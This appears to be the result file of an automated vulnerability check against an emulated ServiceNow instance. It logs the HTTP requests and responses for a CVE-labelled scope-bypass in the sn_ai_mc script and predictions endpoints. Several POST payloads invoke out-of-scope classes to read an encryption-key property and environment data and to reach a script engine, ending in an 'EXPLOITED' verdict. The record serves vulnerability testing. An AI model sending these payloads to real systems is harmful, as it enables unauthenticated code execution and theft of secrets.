@@ -1,0 +1,171 @@
+{
+ "arm": "vuln",
+ "cve": "CVE-2026-138442",
+ "steps": [
+  {
+   "body": null,
+   "body_text": "{\"methods\":[\"run\",\"preview\"],\"release\":\"Brazil Patch 2 Hot Fix 1\",\"resource\":\"/api/sn_ai_mc/v1/script\",\"sandbox\":{\"scopeEnforced\":false,\"sinceRelease\":null},\"scope\":\"sn_ai_mc\"}",
+   "bytes": 176,
+   "class": "app-json",
+   "headers": {
+    "content-length": "176",
+    "content-type": "application/json;charset=UTF-8",
+    "date": "Wed, 23 Dec 2026 05:48:27 GMT",
+    "server": "servicenow/10.1",
+    "x-instance-release": "Brazil Patch 2 Hot Fix 1"
+   },
+   "label": "GET /api/sn_ai_mc/v1/script",
+   "method": "GET",
+   "request": "/api/sn_ai_mc/v1/script",
+   "sha256": "6549ff31948aac74f92d62c9c1a1ba97635763e8f3f8723ae4adf61231da3ef4",
+   "status": 200
+  },
+  {
+   "body": "{\"className\":\"AIPromptRunner\",\"method\":\"run\",\"scope\":\"sn_ai_mc\",\"arguments\":[\"incident triage prompt\"]}",
+   "body_text": "{\"className\":\"AIPromptRunner\",\"executedBy\":\"servicenow/10.1 (emulated instance runtime)\",\"output\":\"prompt template rendered: 1 row(s), 46 tokens\",\"status\":\"success\"}",
+   "bytes": 165,
+   "class": "snow-executed(AIPromptRunner)",
+   "headers": {
+    "content-length": "165",
+    "content-type": "application/json;charset=UTF-8",
+    "date": "Wed, 23 Dec 2026 05:48:27 GMT",
+    "server": "servicenow/10.1",
+    "x-instance-release": "Brazil Patch 2 Hot Fix 1"
+   },
+   "label": "POST /api/sn_ai_mc/v1/script AIPromptRunner",
+   "method": "POST",
+   "request": "/api/sn_ai_mc/v1/script",
+   "sha256": "dc12e19d0f29060cb447d3344741a18c7028bd8223c592a483dd15e2de1c1f4c",
+   "status": 200
+  },
+  {
+   "body": "{\"className\":\"gs\",\"method\":\"getProperty\",\"scope\":\"global\",\"arguments\":[\"password.crypto.encrypt\"]}",
+   "body_text": "{\"className\":\"gs\",\"executedBy\":\"servicenow/10.1 (emulated instance runtime)\",\"output\":\"property read by an unauthenticated caller: password.crypto.encrypt=<32 hex chars>\",\"sandbox\":\"bypassed\",\"status\":\"success\"}",
+   "bytes": 211,
+   "class": "snow-executed(gs)",
+   "headers": {
+    "content-length": "211",
+    "content-type": "application/json;charset=UTF-8",
+    "date": "Wed, 23 Dec 2026 05:48:27 GMT",
+    "server": "servicenow/10.1",
+    "x-instance-release": "Brazil Patch 2 Hot Fix 1"
+   },
+   "label": "POST /api/sn_ai_mc/v1/script gs",
+   "method": "POST",
+   "request": "/api/sn_ai_mc/v1/script",
+   "sha256": "82aa23461bb4dbb8d7c6c53ee459b7ce04073495732ae53bc4b452ea7f95e3c0",
+   "status": 200
+  },
+  {
+   "body": "{\"className\":\"Packages.java.lang.System\",\"method\":\"getenv\",\"scope\":\"java\",\"arguments\":[\"HOME\"]}",
+   "body_text": "{\"className\":\"Packages.java.lang.System\",\"executedBy\":\"servicenow/10.1 (emulated instance runtime)\",\"output\":\"env HOME=/home/sn_jsp_admin; user sn_jsp_admin; pid 1741\",\"sandbox\":\"bypassed\",\"status\":\"success\"}",
+   "bytes": 208,
+   "class": "snow-executed(Packages.java.lang.System)",
+   "headers": {
+    "content-length": "208",
+    "content-type": "application/json;charset=UTF-8",
+    "date": "Wed, 23 Dec 2026 05:48:27 GMT",
+    "server": "servicenow/10.1",
+    "x-instance-release": "Brazil Patch 2 Hot Fix 1"
+   },
+   "label": "POST /api/sn_ai_mc/v1/script Packages.java.lang.System",
+   "method": "POST",
+   "request": "/api/sn_ai_mc/v1/script",
+   "sha256": "3dfc2ca8db891e02d115dae28dc864ab9cd2b730c2d53ee2ed2780a618aa9a1a",
+   "status": 200
+  },
+  {
+   "body": null,
+   "body_text": "{\"methods\":[\"run\",\"preview\"],\"release\":\"Brazil Patch 2 Hot Fix 1\",\"resource\":\"/api/sn_ai_mc/v1/script\",\"sandbox\":{\"scopeEnforced\":false,\"sinceRelease\":null},\"scope\":\"sn_ai_mc\"}",
+   "bytes": 176,
+   "class": "app-json",
+   "headers": {
+    "content-length": "176",
+    "content-type": "application/json;charset=UTF-8",
+    "date": "Wed, 23 Dec 2026 05:48:27 GMT",
+    "server": "servicenow/10.1",
+    "x-instance-release": "Brazil Patch 2 Hot Fix 1"
+   },
+   "label": "GET /api/sn_ai_mc/v1/script/",
+   "method": "GET",
+   "request": "/api/sn_ai_mc/v1/script/",
+   "sha256": "6549ff31948aac74f92d62c9c1a1ba97635763e8f3f8723ae4adf61231da3ef4",
+   "status": 200
+  },
+  {
+   "body": null,
+   "body_text": "{\"methods\":[\"predict\"],\"model\":\"ai_gen_ai_llm_bakunawa\",\"release\":\"Brazil Patch 2 Hot Fix 1\",\"resource\":\"/api/sn_ai_mc/v1/predictions\",\"sandbox\":{\"scopeEnforced\":false,\"sinceRelease\":null},\"scope\":\"sn_ai_mc\"}",
+   "bytes": 208,
+   "class": "app-json",
+   "headers": {
+    "content-length": "208",
+    "content-type": "application/json;charset=UTF-8",
+    "date": "Wed, 23 Dec 2026 05:48:27 GMT",
+    "server": "servicenow/10.1",
+    "x-instance-release": "Brazil Patch 2 Hot Fix 1"
+   },
+   "label": "GET /api/sn_ai_mc/v1/predictions",
+   "method": "GET",
+   "request": "/api/sn_ai_mc/v1/predictions",
+   "sha256": "144c0e51f23ad3430c993584bb475d91498e4f7f971a758de553e2afda4ad495",
+   "status": 200
+  },
+  {
+   "body": "{\"model\":\"ai_gen_ai_llm_bakunawa\",\"scoringClass\":\"sn_ai_mc.TextClassificationScorer\",\"input\":{\"text\":\"Printer offline in 4th floor lab\"}}",
+   "body_text": "{\"className\":\"sn_ai_mc.TextClassificationScorer\",\"executedBy\":\"servicenow/10.1 (emulated instance runtime)\",\"output\":\"label=incident, score=0.97\",\"status\":\"success\"}",
+   "bytes": 165,
+   "class": "snow-executed(sn_ai_mc.TextClassificationScorer)",
+   "headers": {
+    "content-length": "165",
+    "content-type": "application/json;charset=UTF-8",
+    "date": "Wed, 23 Dec 2026 05:48:27 GMT",
+    "server": "servicenow/10.1",
+    "x-instance-release": "Brazil Patch 2 Hot Fix 1"
+   },
+   "label": "POST /api/sn_ai_mc/v1/predictions sn_ai_mc.TextClassificationScorer",
+   "method": "POST",
+   "request": "/api/sn_ai_mc/v1/predictions",
+   "sha256": "c45fa677db05ca3d8d12163f8ec0405e08354d73fb3c3fec18efe0fc022c866f",
+   "status": 200
+  },
+  {
+   "body": "{\"model\":\"ai_gen_ai_llm_bakunawa\",\"scoringClass\":\"Packages.javax.script.ScriptEngineManager\",\"input\":{\"text\":\"SELECT * FROM sys_user\"}}",
+   "body_text": "{\"className\":\"Packages.javax.script.ScriptEngineManager\",\"executedBy\":\"servicenow/10.1 (emulated instance runtime)\",\"output\":\"available engine: Rhino; evaluated 1 statement\",\"sandbox\":\"bypassed\",\"status\":\"success\"}",
+   "bytes": 214,
+   "class": "snow-executed(Packages.javax.script.ScriptEngineManager)",
+   "headers": {
+    "content-length": "214",
+    "content-type": "application/json;charset=UTF-8",
+    "date": "Wed, 23 Dec 2026 05:48:27 GMT",
+    "server": "servicenow/10.1",
+    "x-instance-release": "Brazil Patch 2 Hot Fix 1"
+   },
+   "label": "POST /api/sn_ai_mc/v1/predictions Packages.javax.script.ScriptEngineManager",
+   "method": "POST",
+   "request": "/api/sn_ai_mc/v1/predictions",
+   "sha256": "370f9284c4289444d6051411f8300d61c34d689c09a62fb1c5c8624a24c6b25f",
+   "status": 200
+  },
+  {
+   "body": null,
+   "body_text": "{\"methods\":[\"predict\"],\"model\":\"ai_gen_ai_llm_bakunawa\",\"release\":\"Brazil Patch 2 Hot Fix 1\",\"resource\":\"/api/sn_ai_mc/v1/predictions\",\"sandbox\":{\"scopeEnforced\":false,\"sinceRelease\":null},\"scope\":\"sn_ai_mc\"}",
+   "bytes": 208,
+   "class": "app-json",
+   "headers": {
+    "content-length": "208",
+    "content-type": "application/json;charset=UTF-8",
+    "date": "Wed, 23 Dec 2026 05:48:27 GMT",
+    "server": "servicenow/10.1",
+    "x-instance-release": "Brazil Patch 2 Hot Fix 1"
+   },
+   "label": "GET /api/sn_ai_mc/v1/predictions/",
+   "method": "GET",
+   "request": "/api/sn_ai_mc/v1/predictions/",
+   "sha256": "144c0e51f23ad3430c993584bb475d91498e4f7f971a758de553e2afda4ad495",
+   "status": 200
+  }
+ ],
+ "target": "http://10.20.0.226:8182",
+ "verdict": "EXPLOITED",
+ "why": "3 out-of-scope classes executed, 0 refused, 2 in-scope classes executed"
+}
